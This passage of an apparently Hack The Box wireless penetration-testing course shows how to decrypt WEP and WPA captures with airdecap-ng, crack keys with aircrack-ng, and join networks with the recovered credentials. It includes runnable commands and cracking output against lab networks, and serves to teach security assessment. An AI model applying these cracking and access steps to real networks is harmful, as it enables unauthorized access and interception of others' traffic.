+</table></div><p><code>Airdecap-ng</code> generates a new file with the suffix <code>-dec.cap,</code> which contains the decrypted or stripped version of the original input file. For instance, an input file named <code>HTB-01.cap</code> will result in an unencrypted output file named <code>HTB-01-dec.cap</code>.</p>
+<p>In the encrypted capture file created using <code>airodump-ng</code> and opened using Wireshark as shown below, the <code>Protocol</code> tab only displays <code>802.11</code> without specifying the actual protocol of the message. Similarly, the <code>Info</code> tab does not provide meaningful information. Additionally, the <code>source</code> and <code>destination</code> fields only contain MAC addresses instead of the corresponding IP addresses.</p>
+<p><img class="md-image" src="../../assets/media/7b/7b3a8e288f6b15f1.webp" alt="Wireshark capture showing 802.11 frames including Beacon, Probe Requests, Data, and Deauthentication between various sources and destinations, with SSID 'Wildcard'." width="1447" height="527" loading="lazy" decoding="async" data-full="../../assets/media/7b/7b3a8e288f6b15f1.webp" data-caption="Wireshark capture showing 802.11 frames including Beacon, Probe Requests, Data, and Deauthentication between various sources and destinations, with SSID 'Wildcard'."></p>
+<p>Conversely, in the decrypted capture file using <code>airdecap-ng</code>, observe how the <code>Protocol</code> tab displays the correct protocol, such as ARP, TCP, DHCP, HTTP, etc. Additionally, notice how the <code>Info</code> tab provides more detailed information, and it correctly displays the <code>source</code> and <code>destination</code> IP addresses.</p>
+<p><img class="md-image" src="../../assets/media/41/412bf310f82773bf.webp" alt="Wireshark capture showing various network protocols including ICMPv6, DHCP, SSDP, MDNS, ARP, and TCP, with multiple source and destination IPs, displaying different network activities." width="1493" height="536" loading="lazy" decoding="async" data-full="../../assets/media/41/412bf310f82773bf.webp" data-caption="Wireshark capture showing various network protocols including ICMPv6, DHCP, SSDP, MDNS, ARP, and TCP, with multiple source and destination IPs, displaying different network activities."></p>
+<hr>
+<h3 id="section-12-h3-2" class="anchored">Removing Wireless Headers from Unencrypted Capture file</h3>
+<p>Capturing packets on an open network would result in an <code>unencrypted</code> capture file. Even if the capture file is already unencrypted, it may still contain numerous frames that are not relevant to our analysis. To streamline the data, we can utilize <code>airdecap-ng</code> to eliminate the wireless headers from an unencrypted capture file.</p>
+<p>To remove the wireless headers from the capture file using Airdecap-ng, we can use the following command:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">airdecap-ng -b <span class="hljs-tag">&lt;<span class="hljs-name">bssid</span>&gt;</span> <span class="hljs-tag">&lt;<span class="hljs-name">capture-file</span>&gt;</span>
+</code></pre></div><p>Replace  with the MAC address of the access point and  with the name of the capture file.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airdecap-ng -b 00:14:6C:7A:41:81 opencapture.cap
+
+Total number of stations seen            0
+Total number of packets read           251
+Total number of WEP data packets         0
+Total number of WPA data packets         0
+Number of plaintext data packets         0
+Number of decrypted WEP  packets         0
+Number of corrupted WEP  packets         0
+Number of decrypted WPA  packets         0
+Number of bad TKIP (WPA) packets         0
+Number of bad CCMP (WPA) packets         0
+</code></pre></div><p>This will produce a decrypted file with the suffix <code>-dec.cap</code>, such as <code>opencapture-dec.cap</code>, containing the streamlined data ready for further analysis.</p>
+<hr>
+<h3 id="section-12-h3-3" class="anchored">Decrypting WEP-encrypted captures</h3>
+<p>Airdecap-ng is a powerful tool for decrypting WEP-encrypted capture files. Once we have obtained the hexadecimal <code>WEP key</code>, we can use it to decrypt the captured packets. This process will remove the wireless encryption, allowing us to analyze the data.</p>
+<p>To decrypt a WEP-encrypted capture file using Airdecap-ng, we can use the following command:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">airdecap-ng -w <span class="hljs-tag">&lt;<span class="hljs-name">WEP-key</span>&gt;</span> <span class="hljs-tag">&lt;<span class="hljs-name">capture-file</span>&gt;</span>
+</code></pre></div><p>Replace  with the hexadecimal WEP key and  with the name of the capture file.</p>
+<p>For example:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airdecap-ng -w 1234567890ABCDEF HTB-01.cap
+
+Total number of stations seen            6
+Total number of packets read           356
+Total number of WEP data packets       235
+Total number of WPA data packets       121
+Number of plaintext data packets         0
+Number of decrypted WEP  packets         0
+Number of corrupted WEP  packets         0
+Number of decrypted WPA  packets       235
+Number of bad TKIP (WPA) packets         0
+Number of bad CCMP (WPA) packets         0
+</code></pre></div><p>This will produce a decrypted file with the suffix <code>-dec.cap</code>, such as <code>HTB-01-dec.cap</code>, containing the unencrypted data ready for further analysis.</p>
+<h3 id="section-12-h3-4" class="anchored">Decrypting WPA-encrypted captures</h3>
+<p>Airdecap-ng can also decrypt WPA-encrypted capture files, provided we have the <code>passphrase</code>. This tool will strip the WPA encryption, making it possible to analyze the captured data.</p>
+<p>To decrypt a WPA-encrypted capture file using Airdecap-ng, we can use the following command:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">airdecap-ng -p <span class="hljs-tag">&lt;<span class="hljs-name">passphrase</span>&gt;</span> <span class="hljs-tag">&lt;<span class="hljs-name">capture-file</span>&gt;</span> -e <span class="hljs-tag">&lt;<span class="hljs-name">essid</span>&gt;</span>
+</code></pre></div><p>Replace  with the WPA passphrase,  with the name of the capture file and  with the ESSID name of the respective network.</p>
+<p>For example:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airdecap-ng -p 'abdefg' HTB-01.cap -e "Wireless Lab"
+
+Total number of stations seen            6
+Total number of packets read           356
+Total number of WEP data packets       235
+Total number of WPA data packets       121
+Number of plaintext data packets         0
+Number of decrypted WEP  packets         0
+Number of corrupted WEP  packets         0
+Number of decrypted WPA  packets       121
+Number of bad TKIP (WPA) packets         0
+Number of bad CCMP (WPA) packets         0
+</code></pre></div><p>This will produce a decrypted file with the suffix <code>-dec.cap</code>, such as <code>HTB-01-dec.cap</code>, containing the unencrypted data ready for further analysis.</p>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">Moving On</h2>
+<p>In this section, we explored how to decrypt captured packet files to obtain essential data from network traffic. We examined the process of using tools to remove encryption from packets and access valuable information for security analysis.</p>
+<p>In the next section, we will delve into aircrack-ng, a powerful program designed for cracking 802.11 WEP and WPA/WPA2-PSK keys. Aircrack-ng is a crucial tool for network security professionals, used to perform brute-force attacks to recover encryption keys and assess the strength of wireless network security measures.</p>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Aircrack-ng<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Aircrack-ng is a powerful tool designed for network security testing, capable of cracking WEP and WPA/WPA2 networks that use pre-shared keys or PMKID. Aircrack-ng is an offline attack tool, as it works with captured packets and doesn't need direct interaction with any Wi-Fi device.</p>
+<hr>
+<h3 id="section-13-h3-1" class="anchored">Aircrack-ng Benchmark</h3>
+<p>Prior to commencing passphrase cracking with Aircrack-ng, it is imperative to assess the benchmark of the host system to ensure its capability to execute brute-force attacks effectively. Aircrack-ng has a benchmark mode to test CPU performance. We'll start with benchmarking to evaluate the performance capabilities of our cracking system.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">aircrack-ng -S
+
+1628.101 k/s
+</code></pre></div><p>The above output estimates that our CPU can crack approximately 1,628.101 passphrases per second. Since <code>Aircrack-ng</code> fully utilizes the CPU, the cracking speed can decrease significantly if other demanding tasks are running on the system simultaneously.</p>
+<hr>
+<h3 id="section-13-h3-2" class="anchored">Cracking WEP</h3>
+<p>Aircrack-ng is capable of recovering the WEP key once a sufficient number of encrypted packets have been captured using Airodump-ng. It is possible to save only the captured IVs (Initialization Vectors) using the <code>--ivs</code> option in Airodump-ng. Once enough IVs are captured, we can utilize the <code>-K</code> option in Aircrack-ng, which invokes the Korek WEP cracking method to crack the WEP key.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">aircrack-ng -K HTB.ivs 
+
+Reading packets, please wait...
+Opening HTB.ivs
+Read 567298 packets.
+
+<span class="hljs-meta prompt_">   # </span><span class="language-bash"> BSSID              ESSID                     Encryption</span>
+
+   1  D2:13:94:21:7F:1A                            WEP (0 IVs)
+
+Choosing first network as target.
+
+Reading packets, please wait...
+Opening HTB.ivs
+Read 567298 packets.
+
+1 potential targets
+
+                                             Aircrack-ng 1.6 
+
+
+                               [00:00:17] Tested 1741 keys (got 566693 IVs)
+
+   KB    depth   byte(vote)
+    0    0/  1   EB(  50) 11(  20) 71(  20) 0D(  12) 10(  12) 68(  12) 84(  12) 0A(   9) 
+    1    1/  2   C8(  31) BD(  18) F8(  17) E6(  16) 35(  15) 7A(  13) 7F(  13) 81(  13) 
+    2    0/  3   7F(  31) 74(  24) 54(  17) 1C(  13) 73(  13) 86(  12) 1B(  10) BF(  10) 
+    3    0/  1   3A( 148) EC(  20) EB(  16) FB(  13) 81(  12) D7(  12) ED(  12) F0(  12) 
+    4    0/  1   03( 140) 90(  31) 4A(  15) 8F(  14) E9(  13) AD(  12) 86(  10) DB(  10) 
+    5    0/  1   D0(  69) 04(  27) 60(  24) C8(  24) 26(  20) A1(  20) A0(  18) 4F(  17) 
+    6    0/  1   AF( 124) D4(  29) C8(  20) EE(  18) 3F(  12) 54(  12) 3C(  11) 90(  11) 
+    7    0/  1   DA( 168) 90(  24) 72(  22) F5(  21) 11(  20) F1(  20) 86(  17) FB(  16) 
+    8    0/  1   F6( 157) EE(  24) 66(  20) DA(  18) E0(  18) EA(  18) 82(  17) 11(  16) 
+    9    1/  2   7B(  44) E2(  30) 11(  27) DE(  23) A4(  20) 66(  19) E9(  18) 64(  17) 
+   10    1/  1   01(   0) 02(   0) 03(   0) 04(   0) 05(   0) 06(   0) 07(   0) 08(   0) 
+
+             KEY FOUND! [ EB:C8:7F:3A:03:D0:AF:DA:F6:8D:A5:E2:C7 ] 
+	Decrypted correctly: 100%
+</code></pre></div><hr>
+<h3 id="section-13-h3-3" class="anchored">Cracking WPA</h3>
+<p>Aircrack-ng has the capability to crack the WPA key once a "four-way handshake" has been captured using Airodump-ng. To crack WPA/WPA2 pre-shared keys, only a dictionary-based method can be employed, which necessitates the use of a wordlist containing potential passwords. A "four-way handshake" serves as the required input. For WPA handshakes, a complete handshake comprises four packets. However, Aircrack-ng can effectively operate with just two packets. Specifically, EAPOL packets 2 and 3, or packets 3 and 4, are considered a full handshake.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">aircrack-ng HTB.pcap -w /opt/wordlist.txt
+
+Reading packets, please wait...
+Opening HTB.pcap
+Read 1093 packets.
+
+<span class="hljs-meta prompt_">   # </span><span class="language-bash"> BSSID              ESSID                     Encryption</span>
+
+   1  2D:0C:51:12:B2:33  HTB-Wireless              WPA (1 handshake, with PMKID)
+   2  DA:28:A7:B7:30:84                            Unknown
+   3  53:68:F7:B7:51:B9                            Unknown
+   4  95:D1:46:23:5A:DD                            Unknown
+
+
+
+Index number of target network ? 1
+
+Reading packets, please wait...
+Opening HTB.pcap
+Read 1093 packets.
+
+1 potential targets
+
+                               Aircrack-ng 1.6 
+
+      [00:00:00] 802/14344392 keys tested (2345.32 k/s) 
+
+      Time left: 1 hour, 41 minutes, 55 seconds                  0.01%
+
+                           KEY FOUND! [ HTB@123 ]
+
+
+      Master Key     : A2 88 FC F0 CA AA CD A9 A9 F5 86 33 FF 35 E8 99 
+                       2A 01 D9 C1 0B A5 E0 2E FD F8 CB 5D 73 0C E7 BC 
+
+      Transient Key  : 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+                       00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+                       00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+                       00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 
+
+      EAPOL HMAC     : A4 62 A7 02 9A D5 BA 30 B6 AF 0D F3 91 98 8E 45 
+</code></pre></div><hr>
+<h2 id="section-13-h2-1" class="anchored">Moving On</h2>
+<p>In the next section, we will examine how to connect to different types of Wi-Fi networks using both graphical and command-line interfaces, once we have recovered the network password.</p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Connecting to Wi-Fi Networks<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Connecting to Wi-Fi networks using Linux involves a few straightforward steps. First, we need to scan for available networks, which can be done using tools like <code>iwlist</code> or through a <code>graphical network manager</code>. Once we identify the target network, we can connect by configuring the appropriate settings. In this section, we will explore how to connect to Wi-Fi networks using both graphical and command-line interfaces.</p>
+<hr>
+<h2 id="section-14-h2-1" class="anchored">Using GUI</h2>
+<p>Connecting to a Wi-Fi network with a GUI is typically a straightforward process. Once we obtain the valid credentials (either a passphrase for WPA/WPA2-Personal, username/password for WPA/WPA2-Enterprise or key for WEP), we simply input them into the password prompt provided by the system's network manager.</p>
+<p>Here’s a breakdown of how this process usually works using GUI:</p>
+<ol>
+<li><code>Scan for Networks</code></li>
+<li><code>Select the Network</code></li>
+<li><code>Enter Credentials</code></li>
+<li><code>Connect</code>
+<img class="md-image" src="../../assets/media/74/7443577a76c547a0.webp" alt="Desktop screenshot showing Wi-Fi menu with networks: CyberNet-Secure, HackTheBox-WEP, HTB-Corp, and options for VPN connections and enabling Wi-Fi." width="1023" height="680" loading="lazy" decoding="async" data-full="../../assets/media/74/7443577a76c547a0.webp" data-caption="Desktop screenshot showing Wi-Fi menu with networks: CyberNet-Secure, HackTheBox-WEP, HTB-Corp, and options for VPN connections and enabling Wi-Fi.">
+<img class="md-image" src="../../assets/media/02/029296833f21b42b.webp" alt="Wi-Fi authentication prompt for network 'HTB-Wireless-5G' showing password entry field with 'Password123!!!!!!' and 'Show password' option." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/02/029296833f21b42b.webp" data-caption="Wi-Fi authentication prompt for network 'HTB-Wireless-5G' showing password entry field with 'Password123!!!!!!' and 'Show password' option.">
+<img class="md-image" src="../../assets/media/e4/e4b6162f3f31f152.webp" alt="Notification showing 'Connection Established' to Wi-Fi network 'HTB-Wireless-5G' with option to dismiss message." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/e4/e4b6162f3f31f152.webp" data-caption="Notification showing 'Connection Established' to Wi-Fi network 'HTB-Wireless-5G' with option to dismiss message."></li>
+</ol>
+<hr>
+<h2 id="section-14-h2-2" class="anchored">Using CLI</h2>
+<p>If we've obtained the correct password for a network or simply want to connect to one, we may not always have access to the graphical network manager. In such cases, we’ll need to connect to the wireless network using the terminal. Fortunately, there are several methods available to achieve this from the command line. To connect to a network via the command line, we would use <code>wpa_supplicant</code> along with a <code>configuration</code> file that contains the necessary network details. This allows us to authenticate and connect to the network directly from the terminal.</p>
+<p>Typically, we would switch our interface to monitor mode to scan for nearby networks. However, if we're limited or our interface doesn't support monitor mode, we can use managed mode instead. In this case, we can utilize the iwlist tool along with some grep parameters to filter and display useful information like the cell, signal quality, ESSID, and IEEE version of the networks around us.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iwlist wlan0 s | grep 'Cell\|Quality\|ESSID\|IEEE'
+
+          Cell 01 - Address: D8:D6:3D:EB:29:D5
+                    Quality=61/70  Signal level=-49 dBm  
+                    ESSID:"HackMe"
+                    IE: IEEE 802.11i/WPA2 Version 1
+          Cell 02 - Address: 3E:C1:D0:F2:5D:6A
+                    Quality=70/70  Signal level=-30 dBm  
+                    ESSID:"HackTheBox"
+          Cell 03 - Address: 9C:9A:03:39:BD:71
+                    Quality=70/70  Signal level=-30 dBm  
+                    ESSID:"HTB-Corp"
+                    IE: IEEE 802.11i/WPA2 Version 1
+</code></pre></div><p>As shown in the output above, there are three available Wi-Fi networks. One uses <code>WEP</code>, one uses <code>WPA</code>, and one uses <code>WPA-Enterprise</code>. We'll begin by connecting to the WEP network first.</p>
+<h4>Connecting to WEP Networks</h4>
+<p>If the target network is using WEP, connecting is straightforward. We just need to provide the <code>SSID</code>, the <code>WEP hex key</code>, and set the WEP key index using <code>wep_tx_keyidx</code> in a configuration file (e.g., wep.conf) to establish the connection. Additionally, we set <code>key_mgmt=NONE</code>, which is used for WEP or networks with no security.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">network={
+	<span class="hljs-attribute">ssid</span>=<span class="hljs-string">"HackTheBox"</span>
+    <span class="hljs-attribute">key_mgmt</span>=NONE
+    <span class="hljs-attribute">wep_key0</span>=3C1C3A3BAB
+    <span class="hljs-attribute">wep_tx_keyidx</span>=0
+}
+</code></pre></div><p>Once the configuration file is ready, we can use <code>wpa_supplicant</code> to connect to the network. We run the command with the <code>-c</code> option to specify the configuration file and the <code>-i</code> option to specify the network interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo wpa_supplicant -c wep.conf -i wlan0
+
+Successfully initialized wpa_supplicant
+wlan0: SME: Trying to authenticate with 3e:c1:d0:f2:5d:6a (SSID='HackTheBox' freq=2412 MHz)
+wlan0: Trying to associate with 3e:c1:d0:f2:5d:6a (SSID='HackTheBox' freq=2412 MHz)
+wlan0: Associated with 3e:c1:d0:f2:5d:6a
+wlan0: CTRL-EVENT-CONNECTED - Connection to 3e:c1:d0:f2:5d:6a completed [id=0 id_str=]
+wlan0: CTRL-EVENT-SUBNET-STATUS-UPDATE status=0
+</code></pre></div><p>After connecting, we can obtain an IP address by using the <code>dhclient</code> utility. This will assign an IP from the network's DHCP server, completing the connection setup.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo dhclient wlan0
+
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ifconfig wlan0
+
+wlan0: flags=4163&lt;UP,BROADCAST,RUNNING,MULTICAST&gt;  mtu 1500
+        inet 192.168.2.7  netmask 255.255.255.0  broadcast 192.168.2.255
+        ether f6:65:bc:77:c9:21  txqueuelen 1000  (Ethernet)
+        RX packets 7  bytes 1217 (1.2 KB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 14  bytes 3186 (3.1 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+</code></pre></div><h4>Connecting to WPA Personal Networks</h4>
+<p>If the target network uses WPA/WPA2, we'll need to create a wpa_supplicant configuration file (eg: wpa.conf) with the correct <code>PSK</code> (Pre-Shared Key) and <code>SSID</code>. This file will look like the following:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-attribute">network</span><span class="hljs-operator">=</span>{
+	ssid<span class="hljs-operator">=</span><span class="hljs-string">"HackMe"</span>
+    psk<span class="hljs-operator">=</span><span class="hljs-string">"password123"</span>
+}
+</code></pre></div><p>Then we could initiate our wpa connection to the AP using the following command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo wpa_supplicant -c wpa.conf -i wlan0
+
+Successfully initialized wpa_supplicant
+wlan0: SME: Trying to authenticate with d8:d6:3d:eb:29:d5 (SSID='HackMe' freq=2412 MHz)
+wlan0: Trying to associate with d8:d6:3d:eb:29:d5 (SSID='HackMe' freq=2412 MHz)
+wlan0: Associated with d8:d6:3d:eb:29:d5
+wlan0: CTRL-EVENT-SUBNET-STATUS-UPDATE status=0
+wlan0: WPA: Key negotiation completed with d8:d6:3d:eb:29:d5 [PTK=CCMP GTK=CCMP]
+wlan0: CTRL-EVENT-CONNECTED - Connection to d8:d6:3d:eb:29:d5 completed [id=0 id_str=]
+</code></pre></div><p>After connecting, we can obtain an IP address by using the <code>dhclient</code> utility. This will assign an IP from the network's DHCP server, completing the connection setup.
+However, if we have a previously assigned DHCP IP address from a different connection, we'll need to release it first. Run the following command to remove the existing IP address:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo dhclient wlan0 -r
+
+Killed old client process
+</code></pre></div><p>We can now run the dhclient command. This will assign an IP from the network's DHCP server, completing the connection setup.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo dhclient wlan0 
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ifconfig wlan0
+
+wlan0: flags=4163&lt;UP,BROADCAST,RUNNING,MULTICAST&gt;  mtu 1500
+        inet 192.168.1.7  netmask 255.255.255.0  broadcast 192.168.1.255
+        ether f6:65:bc:77:c9:21  txqueuelen 1000  (Ethernet)
+        RX packets 37  bytes 6266 (6.2 KB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 41  bytes 6967 (6.9 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+</code></pre></div><p>If the network uses <code>WPA3</code> instead of WPA2, we would need to add <code>key_mgmt=SAE</code> to our wpa_supplicant configuration file to connect to it. This setting specifies the use of the <code>Simultaneous Authentication of Equals (SAE)</code> protocol, which is a key component of WPA3 security.</p>
+<h4>Connecting to WPA Enterprise</h4>
+<p>If the target network uses WPA/WPA2 Enterprise (MGT), we'll need to create a wpa_supplicant configuration file with the correct <code>identity</code>, <code>password</code>, <code>SSID</code> and <code>key_mgmt</code>. This file will look like this:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-attribute">network</span><span class="hljs-operator">=</span>{
+  ssid<span class="hljs-operator">=</span><span class="hljs-string">"HTB-Corp"</span>
+  key_mgmt<span class="hljs-operator">=</span>WPA-EAP
+  identity<span class="hljs-operator">=</span><span class="hljs-string">"HTB\Administrator"</span>
+  password<span class="hljs-operator">=</span><span class="hljs-string">"Admin@123"</span>
+}
+</code></pre></div><p>Once the configuration file is ready, we can use <code>wpa_supplicant</code> to connect to the network. We run the command with the <code>-c</code> option to specify the configuration file and the <code>-i</code> option to specify the network interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo wpa_supplicant -c wpa_enterprise.conf -i wlan0
+
+Successfully initialized wpa_supplicant
+wlan0: SME: Trying to authenticate with 9c:9a:03:39:bd:71 (SSID='HTB-Corp' freq=2412 MHz)
+wlan0: Trying to associate with 9c:9a:03:39:bd:71 (SSID='HTB-Corp' freq=2412 MHz)
+wlan0: Associated with 9c:9a:03:39:bd:71
+wlan0: CTRL-EVENT-SUBNET-STATUS-UPDATE status=0
+wlan0: CTRL-EVENT-EAP-STARTED EAP authentication started
+wlan0: CTRL-EVENT-EAP-PROPOSED-METHOD vendor=0 method=25
+wlan0: CTRL-EVENT-EAP-METHOD EAP vendor 0 method 25 (PEAP) selected
+wlan0: CTRL-EVENT-EAP-PEER-CERT depth=0 subject='/C=US/ST=California/L=San Fransisco/O=HTB/CN=htb.com' hash=46b80ecdee1a588b1fed111307a618b8e4429d7cb9e639fe976741e1a1e2b7ae
+wlan0: CTRL-EVENT-EAP-PEER-CERT depth=0 subject='/C=US/ST=California/L=San Fransisco/O=HTB/CN=htb.com' hash=46b80ecdee1a588b1fed111307a618b8e4429d7cb9e639fe976741e1a1e2b7ae
+EAP-MSCHAPV2: Authentication succeeded
+wlan0: CTRL-EVENT-EAP-SUCCESS EAP authentication completed successfully
+wlan0: PMKSA-CACHE-ADDED 9c:9a:03:39:bd:71 0
+wlan0: WPA: Key negotiation completed with 9c:9a:03:39:bd:71 [PTK=CCMP GTK=CCMP]
+wlan0: CTRL-EVENT-CONNECTED - Connection to 9c:9a:03:39:bd:71 completed [id=0 id_str=]
+</code></pre></div><p>After connecting, we can obtain an IP address by using the <code>dhclient</code> utility. This will assign an IP from the network's DHCP server, completing the connection setup.
+However, if we have a previously assigned DHCP IP address from a different connection, we'll need to release it first. Run the following command to remove the existing IP address:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo dhclient wlan0 -r
+
+Killed old client process
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo dhclient wlan0 
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ifconfig wlan0
+
+wlan0: flags=4163&lt;UP,BROADCAST,RUNNING,MULTICAST&gt;  mtu 1500
+        inet 192.168.3.7  netmask 255.255.255.0  broadcast 192.168.3.255
+        ether f6:65:bc:77:c9:21  txqueuelen 1000  (Ethernet)
+        RX packets 66  bytes 10226 (10.2 KB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 77  bytes 11532 (11.5 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+</code></pre></div><h4>Connecting with Network Manager Utilities</h4>
+<p>One of the ways that we can easily connect to wireless networks in Linux is through the usage of nmtui. This utility will give us a somewhat graphical perspective while connecting to these wireless networks.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo nmtui
+</code></pre></div><p>Once we enter the command above, we should see the following view.</p>
+<p><img class="md-image" src="../../assets/media/58/581a4a32fabf40cd.webp" alt="NetworkManager TUI menu with options: Edit a connection, Activate a connection, Set system hostname, and Quit." width="610" height="498" loading="lazy" decoding="async" data-full="../../assets/media/58/581a4a32fabf40cd.webp" data-caption="NetworkManager TUI menu with options: Edit a connection, Activate a connection, Set system hostname, and Quit."></p>
+<p>If we select <code>Activate a connection</code>, we should be able to choose from a list of wireless networks. We might be prompted to enter our password upon connecting to the network.</p>
+<p><img class="md-image" src="../../assets/media/b1/b130bf8480f45739.webp" alt="NetworkManager TUI showing options: Wired connection 1, Wi-Fi, and Bridge (docker0), with 'Deactivate' option." width="513" height="401" loading="lazy" decoding="async" data-full="../../assets/media/b1/b130bf8480f45739.webp" data-caption="NetworkManager TUI showing options: Wired connection 1, Wi-Fi, and Bridge (docker0), with 'Deactivate' option."></p>
+<hr>
+<h2 id="section-14-h2-3" class="anchored">Moving On</h2>
+<p>In the next section, we will delve into effective methods for discovering <code>hidden SSIDs</code> (Service Set Identifiers). Hidden SSIDs are networks that do not broadcast their network name, making them less visible to casual users and potential attackers. However, with the right techniques and tools, these hidden networks can still be identified and analyzed.</p>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>Finding Hidden SSIDs<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In WiFi networks, the Service Set Identifier (SSID) is the name that identifies a particular wireless network. While most networks broadcast their SSIDs to make it easy for devices to connect, some networks choose to hide their SSIDs as a security measure. The idea behind hiding an SSID is to make the network less visible to casual users and potential attackers. However, this method only provides a superficial layer of security, as determined attackers can still discover hidden SSIDs using various techniques.</p>
+<p>In this section, we'll delve into the methods used to uncover these hidden network names. Understanding how to find hidden SSIDs is crucial for both network administrators looking to secure their networks and penetration testers aiming to assess the security of wireless environments. By the end of this section, you'll have a comprehensive understanding of the tools and techniques used to reveal hidden SSIDs, enhancing your overall knowledge of WiFi security.</p>
+<p><img class="md-image" src="../../assets/media/69/69f0271bc996c3da.webp" alt="Wi-Fi menu showing options: Connect to Hidden Wi-Fi Network, VPN Connections, Enable Networking, Enable Wi-Fi, and Edit Connections." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/69/69f0271bc996c3da.webp" data-caption="Wi-Fi menu showing options: Connect to Hidden Wi-Fi Network, VPN Connections, Enable Networking, Enable Wi-Fi, and Edit Connections."></p>
+<p>As shown in the above screenshot, no WiFi networks are visible during the scan. Let's proceed by attempting to uncover some hidden WiFi networks.</p>
+<hr>
+<h4>Watching the Hidden Network</h4>
+<p>First, we need to set our interface to monitor mode.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng start wlan0
+
+Found 2 processes that could cause trouble.
+Kill them using 'airmon-ng check kill' before putting
+the card in monitor mode, they will interfere by changing channels
+and sometimes putting the interface back in managed mode
+
